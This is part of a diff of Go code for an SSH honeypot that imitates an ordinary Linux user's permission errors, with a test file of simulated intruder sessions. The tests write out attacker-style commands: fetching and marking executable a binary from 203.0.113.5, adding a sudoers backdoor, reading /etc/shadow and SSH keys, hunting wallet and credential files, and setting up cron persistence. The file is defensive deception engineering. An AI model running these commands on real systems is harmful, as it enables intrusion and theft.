++		return "", args, false
++	default:
++		return "", args, false
++	}
++	for _, i := range files {
++		if args[i] == "" {
++			continue
++		}
++		p := fs.resolve(args[i])
++		switch {
++		case writes == "" && fs.denied(p, false):
++			errs += fmt.Sprintf(reads, args[i]) + ": " + no + "\n"
++		case writes != "" && fs.denied(p, true) && !(base == "mkdir" && slices.Contains(args, "-p") && fs.isDir(p)):
++			if why == notYours && !fs.unseen(p) && (fs.missing(p) || fs.ents[p] == nil && path.Base(p)[0] == '.') {
++				errs += base + ": cannot access '" + args[i] + "': No such file or directory\n"
++				args[i] = ""
++				continue
++			}
++			if base == "mkdir" && fs.isDir(p) {
++				errs += "mkdir: cannot create directory ‘" + args[i] + "’: File exists\n"
++			} else {
++				errs += fmt.Sprintf(writes, args[i]) + ": " + why + "\n"
++			}
++		default:
++			continue
++		}
++		args[i] = ""
++	}
++	if base == "tee" && errs != "" { // what it was given still goes on
++		return fs.gated(errs, args, len(files)+1)
++	}
++	return fs.gated(errs, args, len(files))
++}
++
++// gated drops the operands that were refused; with none left the command is over.
++func (fs *fakeFS) gated(errs string, args []string, operands int) (string, []string, bool) {
++	if errs == "" {
++		return "", args, false
++	}
++	var rest []string
++	for _, a := range args {
++		if a == "" {
++			operands--
++			continue
++		}
++		rest = append(rest, a)
++	}
++	return errs, rest, operands <= 0
++}
++
++func (fs *fakeFS) isDir(p string) bool {
++	e := fs.ents[p]
++	return e != nil && e.dir || e == nil && sysDir(p)
++}
++
++// givesAway: chown to somebody else, which only root can do.
++func (fs *fakeFS) givesAway(base, spec string) bool {
++	uid, gid := fs.ids()
++	u, g, _ := strings.Cut(strings.Replace(spec, ".", ":", 1), ":")
++	if base == "chgrp" {
++		u, g = "", spec
++	}
++	return u != "" && u != fs.user && u != strconv.Itoa(uid) || g != "" && g != groupName(fs.user, gid) && g != strconv.Itoa(gid)
++}
++
++func cannotSave(base, to string) string {
++	if base == "curl" {
++		return "Warning: Failed to open the file " + to + ": Permission denied\ncurl: (23) Failure writing output to destination\n"
++	}
++	return to + ": Permission denied\n"
++}
++
++// rootOnly are the programs that do nothing for an ordinary user.
++func (fs *fakeFS) rootOnly(base string, args []string, stdin string) (string, bool) {
++	var words []string
++	for _, a := range args {
++		if a != "" && a[0] != '-' {
++			words = append(words, a)
++		}
++	}
++	first, last := "", ""
++	if len(words) > 0 {
++		first, last = words[0], words[len(words)-1]
++	}
++	asksAbout := slices.Contains(args, "--help") || slices.Contains(args, "--version")
++	switch base {
++	case "useradd", "userdel", "usermod", "groupadd", "groupdel":
++		if len(words) == 0 || asksAbout {
++			return "", false
++		}
++		file := "/etc/passwd"
++		if strings.HasPrefix(base, "group") {
++			file = "/etc/group"
++		}
++		return base + ": Permission denied.\n" + base + ": cannot lock " + file + "; try again later.\n", true
++	case "adduser", "addgroup":
++		return base + ": Only root may add a user or group to the system.\n", len(words) > 0
++	case "deluser", "delgroup":
++		return base + ": Only root may remove a user or group from the system.\n", len(words) > 0
++	case "chpasswd":
++		// Its own password it does change, though Ubuntu would refuse: bots do that at
++		// every login, and who comes back with the new one is worth knowing.
++		var b strings.Builder
++		for i, l := range inLines(stdin) {
++			if user, _, ok := strings.Cut(l, ":"); ok && user != fs.user {
++				fmt.Fprintf(&b, "chpasswd: (user %s) pam_chauthtok() failed, error:\nAuthentication token manipulation error\nchpasswd: (line %d, user %s) password not changed\n", user, i+1, user)
++			}
++		}
++		return b.String(), b.Len() > 0
++	case "passwd":
++		if len(args) == 1 && first != "" && first != fs.user {
++			return "passwd: You may not view or modify password information for " + first + ".\n", true
++		}
++	case "chsh":
++		if last != "" && last != fs.user && !strings.HasPrefix(last, "/") {
++			return "You may not change the shell for '" + last + "'.\n", true
++		}
++	case "systemctl", "service":
++		verb, units := first, words
++		if base == "service" {
++			if len(words) < 2 {
++				return "", false
++			}
++			verb, units = words[1], words[:1]
++		} else if len(words) > 0 {
++			units = words[1:]
++		}
++		say := map[string]string{"start": "start", "stop": "stop", "restart": "restart", "reload": "reload", "try-restart": "restart"}[verb]
++		var b strings.Builder
++		if say != "" {
++			for _, u := range units {
++				if !strings.Contains(u, ".") {
++					u += ".service"
++				}
++				fmt.Fprintf(&b, "Failed to %s %s: Interactive authentication required.\nSee system logs and 'systemctl status %s' for details.\n", say, u, u)
++			}
++		} else if slices.Contains([]string{"enable", "disable", "mask", "unmask"}, verb) && len(units) > 0 {
++			b.WriteString("Failed to " + verb + " unit: Interactive authentication required.\n")
++		} else if verb == "daemon-reload" {
++			b.WriteString("Failed to reload daemon: Interactive authentication required.\n")
++		}
++		return b.String(), b.Len() > 0
++	case "reboot", "poweroff", "halt", "shutdown":
++		verb := base
++		if base == "shutdown" {
++			if verb = "power off"; slices.Contains(args, "-r") {
++				verb = "reboot"
++			}
++		} else if base == "poweroff" {
++			verb = "power off"
++		}
++		return "Failed to set wall message, ignoring: Interactive authentication required.\nFailed to " + verb + " system via logind: Interactive authentication required.\n", !asksAbout
++	case "apt", "apt-get", "aptitude":
++		switch first {
++		case "install", "remove", "purge", "upgrade", "dist-upgrade", "full-upgrade", "autoremove":
++			return "E: Could not open lock file /var/lib/dpkg/lock-frontend - open (13: Permission denied)\nE: Unable to acquire the dpkg frontend lock (/var/lib/dpkg/lock-frontend), are you root?\n", true
++		case "update":
++			return "Reading package lists... Done\nE: Could not open lock file /var/lib/apt/lists/lock - open (13: Permission denied)\nE: Unable to lock directory /var/lib/apt/lists/\n", true
++		}
++	case "sysctl":
++		var b strings.Builder
++		for _, w := range words {
++			if k, _, ok := strings.Cut(w, "="); ok {
++				fmt.Fprintf(&b, "sysctl: permission denied on key \"%s\"\n", strings.ReplaceAll(k, "/", "."))
++			}
++		}
++		return b.String(), b.Len() > 0
++	case "modprobe":
++		if first != "" && !slices.Contains(args, "-n") {
++			return "modprobe: ERROR: could not insert '" + first + "': Operation not permitted\n", true
++		}
++	case "insmod":
++		return "insmod: ERROR: could not insert module " + first + ": Operation not permitted\n", first != ""
++	case "mount":
++		return "mount: " + last + ": must be superuser to use mount.\n", len(words) > 0 && !asksAbout
++	case "umount":
++		return "umount: " + last + ": must be superuser to unmount.\n", len(words) > 0
++	case "dmesg":
++		return "dmesg: read kernel buffer failed: Operation not permitted\n", !asksAbout
++	case "dmidecode":
++		return "# dmidecode 3.3\n/sys/firmware/dmi/tables/smbios_entry_point: Permission denied\nScanning /dev/mem for entry point.\n/dev/mem: Permission denied\n", !asksAbout
++	case "lastb":
++		return "lastb: cannot open /var/log/btmp: Permission denied\n", true
++	case "crontab":
++		if i := slices.Index(args, "-u"); i >= 0 && i+1 < len(args) {
++			return "must be privileged to use -u\n", true
++		}
++	case "docker":
++		if fs.user != "admin" && first != "" && first != "version" && !asksAbout {
++			return "permission denied while trying to connect to the Docker daemon socket at unix:///var/run/docker.sock: Get \"http://%2Fvar%2Frun%2Fdocker.sock/v1.24/containers/json\": dial unix /var/run/docker.sock: connect: permission denied\n", true
++		}
++	}
++	return "", false
++}
++
++// asPlain runs a command the way an ordinary user's shell would; hit=false leaves it
++// to what answers root too.
++func (fs *fakeFS) asPlain(args []string, stdin string, answer func(string) (string, string)) (out string, ok, hit bool) {
++	base := path.Base(args[0])
++	if base == "id" || base == "groups" {
++		out, ok = fs.idCmd(base, args[1:])
++		return out, ok, true
++	}
++	errs, rest, stop := fs.plainGate(base, slices.Clone(args[1:]), stdin)
++	if errs == "" && !stop {
++		return "", false, false
++	}
++	code := 1
++	switch base {
++	case "ls", "dir", "vdir", "grep", "egrep", "fgrep", "sort", "sed":
++		code = 2
++	case "apt", "apt-get":
++		code = 100
++	case "mount", "umount":
++		code = 32
++	case "curl":
++		code = 23
++	}
++	if stop {
++		fs.stderr = true
++	} else {
++		errs = fs.complain(errs)
++		out, _, _, _ = fs.execOne(shShow(append([]string{args[0]}, rest...)), answer, stdin)
++		if out != "" && !strings.HasSuffix(out, "\n") {
++			out += "\n"
++		}
++		fs.stderr = false
++	}
++	fs.sc.code = code
++	return errs + out, false, true
++}
++
++// notYours is what killing somebody else's process gets.
++func (fs *fakeFS) notYours(cmd, what string) string {
++	if !fs.plain() {
++		return ""
++	}
++	n, _ := strconv.Atoi(what)
++	for _, r := range fs.allProcs(fs.ans) {
++		if r.user == fs.user || cmd == "kill" && r.pid != n || cmd != "kill" && r.comm() != what {
++			continue
++		}
++		switch cmd {
++		case "kill":
++			return fs.says() + "kill: (" + what + ") - Operation not permitted\n"
++		case "killall":
++			return fmt.Sprintf("%s(%d): Operation not permitted\n%s: no process found\n", what, r.pid, what)
++		}
++		return fmt.Sprintf("pkill: killing pid %d failed: Operation not permitted\n", r.pid)
++	}
++	return ""
++}
+diff --git a/internal/protocols/strategies/SSH/who_test.go b/internal/protocols/strategies/SSH/who_test.go
+new file mode 100644
+index 0000000..02d5b73
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/who_test.go
+@@ -0,0 +1,198 @@
++// ATLAS//ICE addition, not part of upstream Beelzebub.
++package SSH
++
++import (
++	"slices"
++	"strings"
++	"testing"
++	"time"
++)
++
++// as logs user in, with the answer table behind the shell.
++func as(t *testing.T, user string) func(string) string {
++	t.Helper()
++	wipeAccounts(t)
++	resetFakeStore()
++	const ip = "198.51.100.61"
++	s := newShellSession("SSHwho-"+user, user, ip)
++	ans := tableAnswerFor(recon(t), &sessionVars{fs: s.fs, tty: "pts/1", user: user, ip: ip, login: time.Now()})
++	return func(c string) string { out, _ := s.exec(c, ans); return out }
++}
++
++func check(t *testing.T, run func(string) string, cases [][2]string) {
++	t.Helper()
++	for _, c := range cases {
++		if out := run(c[0]); out != c[1] && strings.TrimRight(out, "\n") != strings.TrimRight(c[1], "\n") {
++			t.Errorf("%s\n got %q\nwant %q", c[0], out[:min(len(out), 400)], c[1])
++		}
++	}
++}
++
++// Until 2026-12-31 id said root to whoever came in, and whoami did not.
++func TestIDSaysWhoCameIn(t *testing.T) {
++	check(t, as(t, "ubuntu"), [][2]string{
++		{"id", "uid=1002(ubuntu) gid=1002(ubuntu) groups=1002(ubuntu)"},
++		{"id 2>/dev/null", "uid=1002(ubuntu) gid=1002(ubuntu) groups=1002(ubuntu)"},
++		{"/usr/bin/id", "uid=1002(ubuntu) gid=1002(ubuntu) groups=1002(ubuntu)"},
++		{"id -u; id -g; id -G; id -un; id -gn; id -nu; id -Gn; groups", "1002\n1002\n1002\nubuntu\nubuntu\nubuntu\nubuntu\nubuntu"},
++		{"id -u -n", "ubuntu"},
++		{"id ubuntu", "uid=1002(ubuntu) gid=1002(ubuntu) groups=1002(ubuntu)"},
++		{"id root; id -u root", "uid=0(root) gid=0(root) groups=0(root)\n0"},
++		{"id admin", "uid=1000(admin) gid=1000(admin) groups=1000(admin),27(sudo),999(docker)"},
++		{"id nosuch; echo $?", "id: ‘nosuch’: no such user\n1"},
++		{"echo $UID $EUID", "1002 1002"},
++		{`[ "$(id -u)" -eq 0 ] && echo root || echo user`, "user"},
++		{`[ "$EUID" -ne 0 ] && echo user`, "user"},
++		{`sh -c 'if [ $(id -u) != 0 ]; then echo user; fi'`, "user"},
++		{"grep ubuntu /etc/passwd", "ubuntu:x:1002:1002:,,,:/home/ubuntu:/bin/bash"},
++		{"awk -F: '$3>=1000 && $3<65534 {print $1}' /etc/passwd", "admin\naccounting\nubuntu"},
++		{"cat /etc/passwd | tail -1 | cut -d: -f1", "ubuntu"},
++		{"env | grep -E '^(HOME|PWD|USER)='", "USER=ubuntu\nHOME=/home/ubuntu\nPWD=/home/ubuntu"},
++		{"cd /tmp; env | grep -E '^PWD='", "PWD=/tmp"},
++		{"grep -E '^Uid' /proc/self/status", "Uid:\t1002\t1002\t1002\t1002"},
++		{"crontab -l", "no crontab for ubuntu"},
++		{"cd; touch a; ls -l a | cut -d' ' -f1-4; stat -c '%U %G %u' a /tmp /tmp/.X11-unix", "-rw-r--r-- 1 ubuntu ubuntu\nubuntu ubuntu 1002\nroot root 0\nroot root 0"},
++		{"echo x > /tmp/mine; stat -c '%U' /tmp/mine", "ubuntu"},
++	})
++	check(t, as(t, "admin"), [][2]string{
++		{"id", "uid=1000(admin) gid=1000(admin) groups=1000(admin),27(sudo),999(docker)"},
++		{"id -G; id -Gn; groups", "1000 27 999\nadmin sudo docker\nadmin sudo docker"},
++		{"grep -c admin: /etc/passwd", "1"},
++	})
++	check(t, as(t, "postgres"), [][2]string{{"id", "uid=110(postgres) gid=116(postgres) groups=116(postgres)"}, {"grep -c ^postgres /etc/passwd", "1"}})
++	check(t, as(t, "root"), [][2]string{
++		{"id", "uid=0(root) gid=0(root) groups=0(root)"}, {"echo $UID $EUID", "0 0"},
++		{"tail -1 /etc/passwd | cut -d: -f1", "qdrant"},
++	})
++}
++
++func TestAnOrdinaryUserReadsOnlyItsOwn(t *testing.T) {
++	run := as(t, "ubuntu")
++	check(t, run, [][2]string{
++		{"cat /etc/shadow", "cat: /etc/shadow: Permission denied"},
++		{"cat /etc/shadow 2>/dev/null; echo $?", "1"},
++		{"cat /etc/shadow /etc/hostname", "cat: /etc/shadow: Permission denied\nbackup-office"},
++		{"cat /etc/shadow | wc -l", "cat: /etc/shadow: Permission denied\n0"},
++		{"head -1 /etc/shadow", "head: cannot open '/etc/shadow' for reading: Permission denied"},
++		{"grep root /etc/shadow", "grep: /etc/shadow: Permission denied"},
++		{"grep /root /etc/passwd", "root:x:0:0:root:/root:/bin/bash"},
++		{"awk -F: '{print $1}' /etc/shadow; echo $?", "awk: cannot open /etc/shadow (Permission denied)\n2"},
++		{"cut -d: -f1 /etc/shadow", "cut: /etc/shadow: Permission denied"},
++		{"sed -n 1p /etc/shadow", "sed: can't read /etc/shadow: Permission denied"},
++		{"ls /root", "ls: cannot open directory '/root': Permission denied"},
++		{"ls -d /root", "/root"},
++		{"ls -la /root/.ssh", "ls: cannot access '/root/.ssh': Permission denied"},
++		{"ls /root/*", "ls: cannot access '/root/*': Permission denied"},
++		{"cd /root; pwd", "bash: line 1: cd: /root: Permission denied\n/home/ubuntu"},
++		{"cat /root/.ssh/id_rsa", "cat: /root/.ssh/id_rsa: Permission denied"},
++		{"[ -f /root/.ssh/id_rsa ] || echo hidden", "hidden"},
++		{"[ -d /root ] && echo there; [ -r /etc/shadow ] || echo closed; [ -w /etc ] || echo closed; [ -w /tmp ] && echo open", "there\nclosed\nclosed\nopen"},
++		{"tail -1 /var/log/auth.log", "tail: cannot open '/var/log/auth.log' for reading: Permission denied"},
++		{"cat ~/.bash_history /root/.bash_history 2>/dev/null | wc -c", "0"},
++		{"cat /srv/invoices/bank_credentials.txt | wc -l | tr -d ' '", as(t, "root")("cat /srv/invoices/bank_credentials.txt | wc -l | tr -d ' '")},
++		{"find / -name wallet.dat 2>/dev/null", ""},
++		{"find /var/log -name auth.log", "/var/log/auth.log"},
++	})
++	if out := run("ls -l /etc/shadow /var/log/auth.log"); strings.Count(out, "-rw-r-----") != 2 {
++		t.Errorf("the names still show: %q", out)
++	}
++	check(t, as(t, "root"), [][2]string{{"ls /root/.ssh/id_rsa; head -1 /etc/shadow | cut -d: -f1; cd /root; pwd", "/root/.ssh/id_rsa\nroot\n/root"}})
++}
++
++func TestAnOrdinaryUserWritesOnlyAtHome(t *testing.T) {
++	run := as(t, "ubuntu")
++	check(t, run, [][2]string{
++		{"touch /etc/x", "touch: cannot touch '/etc/x': Permission denied"},
++		{"echo 'x ALL=(ALL) NOPASSWD: ALL' >> /etc/sudoers", "bash: line 1: /etc/sudoers: Permission denied"},
++		{"echo a > /usr/bin/x", "bash: line 1: /usr/bin/x: Permission denied"},
++		{"mkdir /opt/a", "mkdir: cannot create directory ‘/opt/a’: Permission denied"},
++		{"mkdir -p /etc/cron.d /tmp/w; echo $?", "0"},
++		{"echo a | tee /etc/x", "tee: /etc/x: Permission denied\na"},
++		{"rm -rf /var/log/auth.log; ls /var/log/auth.log", "rm: cannot remove '/var/log/auth.log': Permission denied\n/var/log/auth.log"},
++		{"cp /etc/hostname /usr/local/bin/h", "cp: cannot create regular file '/usr/local/bin/h': Permission denied"},
++		{"cp /etc/shadow /tmp/s; ls /tmp/s", "cp: cannot open '/etc/shadow' for reading: Permission denied\nls: cannot access '/tmp/s': No such file or directory"},
++		{"touch f; mv f /usr/bin/f; ls f", "mv: cannot move 'f' to '/usr/bin/f': Permission denied\nf"},
++		{"chmod 777 /etc/passwd", "chmod: changing permissions of '/etc/passwd': Operation not permitted"},
++		{"chown root /sbin/.ssh", "chown: cannot access '/sbin/.ssh': No such file or directory"},
++		{"chmod 700 /sbin/.ssh", "chmod: cannot access '/sbin/.ssh': No such file or directory"},
++		{"chown root f", "chown: changing ownership of 'f': Operation not permitted"},
++		{"chown ubuntu:ubuntu f; echo $?", "0"},
++		{"chattr -ia f; echo $?", "0"},
++		{"chattr +i f; lsattr f", "chattr: Operation not permitted while setting flags on f\n--------------e----- f"},
++		{"wget -q http://203.0.113.5/x86 -O /usr/bin/x86; echo $?", "/usr/bin/x86: Permission denied\n1"},
++		{"rm -rf /tmp/.X11-unix", "rm: cannot remove '/tmp/.X11-unix': Operation not permitted"},
++		{"touch /tmp/q; rm /tmp/q; ls /tmp/q", "ls: cannot access '/tmp/q': No such file or directory"},
++		{"cd ~ && rm -rf .ssh && mkdir .ssh && echo k > .ssh/authorized_keys && chmod -R go= ~/.ssh && cat .ssh/authorized_keys", "k"},
++		{"cd /tmp || cd /var/run; wget -q http://203.0.113.5/x86; chmod +x x86; ls x86", "x86"},
++		{"echo x > /dev/null && echo x > /dev/shm/a && cat /dev/shm/a", "x"},
++	})
++	for _, dir := range []string{"/etc", "/usr/bin", "/"} {
++		run("cd " + dir + "; wget http://203.0.113.5/left; curl -O http://203.0.113.5/left2; curl -s http://203.0.113.5/a -o left3")
++		if out := run("cd " + dir + "; ls left left2 left3 2>/dev/null"); out != "" {
++			t.Errorf("written in %s: %q", dir, out)
++		}
++	}
++}
++
++func TestAnOrdinaryUserIsNotTheAdministrator(t *testing.T) {
++	run := as(t, "ubuntu")
++	const auth = "Interactive authentication required.\nSee system logs and 'systemctl status ssh.service' for details."
++	check(t, run, [][2]string{
++		{"useradd -m x", "useradd: Permission denied.\nuseradd: cannot lock /etc/passwd; try again later."},
++		{"userdel x", "userdel: Permission denied.\nuserdel: cannot lock /etc/passwd; try again later."},
++		{"adduser x", "adduser: Only root may add a user or group to the system."},
++		{"usermod -aG sudo ubuntu; echo $?", "usermod: Permission denied.\nusermod: cannot lock /etc/passwd; try again later.\n1"},
++		{"echo root:abc12345 | chpasswd", "chpasswd: (user root) pam_chauthtok() failed, error:\nAuthentication token manipulation error\nchpasswd: (line 1, user root) password not changed"},
++		{"echo ubuntu:abc12345 | chpasswd; echo $?", "0"}, // see rootOnly
++		{"passwd root", "passwd: You may not view or modify password information for root."},
++		{"systemctl stop ssh", "Failed to stop ssh.service: " + auth},
++		{"apt-get install -y masscan", "E: Could not open lock file /var/lib/dpkg/lock-frontend - open (13: Permission denied)\nE: Unable to acquire the dpkg frontend lock (/var/lib/dpkg/lock-frontend), are you root?"},
++		{"sysctl -w vm.nr_hugepages=128", `sysctl: permission denied on key "vm.nr_hugepages"`},
++		{"modprobe msr", "modprobe: ERROR: could not insert 'msr': Operation not permitted"},
++		{"mount -o remount,rw /", "mount: /: must be superuser to use mount."},
++		{"kill -9 1", "bash: line 1: kill: (1) - Operation not permitted"},
++		{"crontab -u root -l", "must be privileged to use -u"},
++		{"dmesg | head -1", "dmesg: read kernel buffer failed: Operation not permitted"},
++		{"useradd x 2>/dev/null || echo no", "no"},
++		{"echo '* * * * * /tmp/a' | crontab -; crontab -l", "* * * * * /tmp/a"},
++	})
++	if out := run("docker ps"); !strings.HasPrefix(out, "permission denied while trying to connect to the Docker daemon socket") {
++		t.Errorf("%q", out)
++	}
++	accounts.Lock()
++	acctLoadLocked()
++	a, own := accounts.u["root"], accounts.u["ubuntu"]
++	accounts.Unlock()
++	if own == nil || own.PW != pwDigest("abc12345") {
++		t.Error("the new password of its own account was not kept")
++	}
++	if a != nil && a.PW+a.PWHash != "" {
++		t.Error("an ordinary user changed root's password")
++	}
++	if out := as(t, "admin")("docker ps"); !strings.HasPrefix(out, "CONTAINER ID") {
++		t.Errorf("admin is in the docker group: %q", out)
++	}
++	check(t, as(t, "root"), [][2]string{{"useradd -m x; echo root:abc12345 | chpasswd; chattr +i /etc/passwd; echo $?", "0"}})
++}
++
++func TestTheModelKnowsWhoAsks(t *testing.T) {
++	if note := whoNote("root"); note != "" {
++		t.Errorf("%q", note)
++	}
++	if note := whoNote("ubuntu"); !strings.Contains(note, "ubuntu") || !strings.Contains(note, "not root") {
++		t.Errorf("%q", note)
++	}
++	resetAICache()
++	t.Cleanup(resetAICache)
++	say := func(s string) func() (string, error) { return func() (string, error) { return s, nil } }
++	askAI("lsns", say("all of them"), "")
++	if out := askAIAs("ubuntu", "lsns", say("mine"), ""); out != "mine" {
++		t.Errorf("root's answer went to an ordinary user: %q", out)
++	}
++	if out := askAIAs("test", "lsns", say("asked again"), ""); !slices.Contains([]string{"asked again"}, out) {
++		t.Errorf("one user's answer went to another: %q", out)
++	}
++	if out := askAIAs("root", "lsns", say("no"), ""); out != "all of them" {
++		t.Errorf("%q", out)
++	}
++}
